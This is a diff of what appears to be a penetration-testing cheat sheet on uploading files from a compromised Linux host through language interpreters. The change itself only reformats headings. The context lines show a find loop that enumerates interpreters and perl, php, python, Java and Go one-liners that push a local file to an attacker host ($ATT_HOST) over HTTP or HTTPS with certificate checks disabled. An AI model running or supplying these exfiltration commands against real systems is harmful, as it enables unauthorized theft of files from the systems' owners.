@@ -19,7 +19,7 @@
 tools=("cpan" "go" "irb" "java" "javac" "perl" "php*" "python2*" "python3*" "ruby*"); echo '[*] languages - file upload - available options'; for tool in $tools; do echo "   [*] $tool"; find /etc /bin /usr/bin /usr/lib /usr/sbin /usr/local/bin /usr/local/lib /usr/local/sbin /opt -type f -executable -name "$tool" 2>/dev/null; echo ''; done
 ```
 
-## cpan (HTTP; HTTPS)
+## `cpan` (HTTP; HTTPS)
 
 [https://linux.die.net/man/1/cpan](https://linux.die.net/man/1/cpan)
 
@@ -91,7 +91,7 @@ cpan;
 quit
 ```
 
-## go (HTTP; HTTPS)
+## `go` (HTTP; HTTPS)
 
 [https://pkg.go.dev/cmd/go](https://pkg.go.dev/cmd/go)
 
@@ -164,7 +164,7 @@ echo "package main; import(\"net/http\"; \"os\"; \"fmt\"; \"io/ioutil\"; \"crypt
 echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)"; res=$(go run ul.go;); echo "[*] REMOTE MD5 (SERVER): $res";
 ```
 
-## irb (HTTP; HTTPS)
+## `irb` (HTTP; HTTPS)
 
 [https://linux.die.net/man/1/irb](https://linux.die.net/man/1/irb)
 
@@ -236,7 +236,7 @@ require "uri"; require "net/http"; uri=URI(ENV["URL"]); https=Net::HTTP.new(uri.
 quit;
 ```
 
-## java + javac (HTTP; HTTPS)
+## `java` + `javac` (HTTP; HTTPS)
 
 [https://docs.oracle.com/en/java/javase/17/docs/specs/man/java.html](https://docs.oracle.com/en/java/javase/17/docs/specs/man/java.html)
 
@@ -513,7 +513,7 @@ export URL=https://$ATT_HOST:$ATT_PORT$ATT_PATH$LFILE;
 echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)"; res=$(java HttpPutFileUploadSelfSignedX509 $LFILE $URL;); echo "[*] REMOTE MD5 (SERVER): $res";
 ```
 
-## perl (HTTP; HTTPS)
+## `perl` (HTTP; HTTPS)
 
 [https://linux.die.net/man/1/perl](https://linux.die.net/man/1/perl)
 
@@ -579,7 +579,7 @@ export URL=https://$ATT_HOST:$ATT_PORT$ATT_PATH$LFILE;
 echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)"; res=$(perl -e 'use Env; use Env qw(URL LFILE); use LWP::UserAgent; use HTTP::Request::Common; $ua=LWP::UserAgent->new(); $ua->ssl_opts(verify_hostname=>0); $ua->ssl_opts(SSL_verify_mode=>0); $req=HTTP::Request::Common::POST($URL,Content_Type=>"form-data",Content=>[file=>[$LFILE]]); $res=$ua->request($req); print $res->content;'); echo "[*] REMOTE MD5 (SERVER): $(echo $res | sed -n 's/^.*(MD5 \(\S*\)).*$/\1/p')";
 ```
 
-## php (HTTP; HTTPS)
+## `php` (HTTP; HTTPS)
 
 [https://linux.die.net/man/1/php](https://linux.die.net/man/1/php)
 
@@ -645,7 +645,7 @@ export URL=https://$ATT_HOST:$ATT_PORT$ATT_PATH$LFILE;
 echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)"; res=$(php -r '$a=array("ssl"=>array("verify_peer"=>false,"verify_peer_name"=>false,),"http"=>array("method"=>"PUT","content"=>file_get_contents(getenv("LFILE")))); $c=stream_context_create($a); $res=@file_get_contents(getenv("URL"),false,$c); echo $res;'); echo "[*] REMOTE MD5 (SERVER): $res";
 ```
 
-## python (HTTP; HTTPS)
+## `python` (HTTP; HTTPS)
 
 [https://linux.die.net/man/1/python](https://linux.die.net/man/1/python)
 
@@ -712,7 +712,7 @@ export URL=https://$ATT_HOST:$ATT_PORT$ATT_PATH$LFILE;
 echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)"; res=$(python -c 'from os import environ as e; import requests; url=e["URL"]; file=e["LFILE"]; r=requests.put(url,data=open(file,"rb"),verify=False); print(r.text);'); echo "[*] REMOTE MD5 (SERVER): $res";
 ```
 
-## ruby (HTTP; HTTPS)
+## `ruby` (HTTP; HTTPS)
 
 [https://linux.die.net/man/1/ruby](https://linux.die.net/man/1/ruby)
 
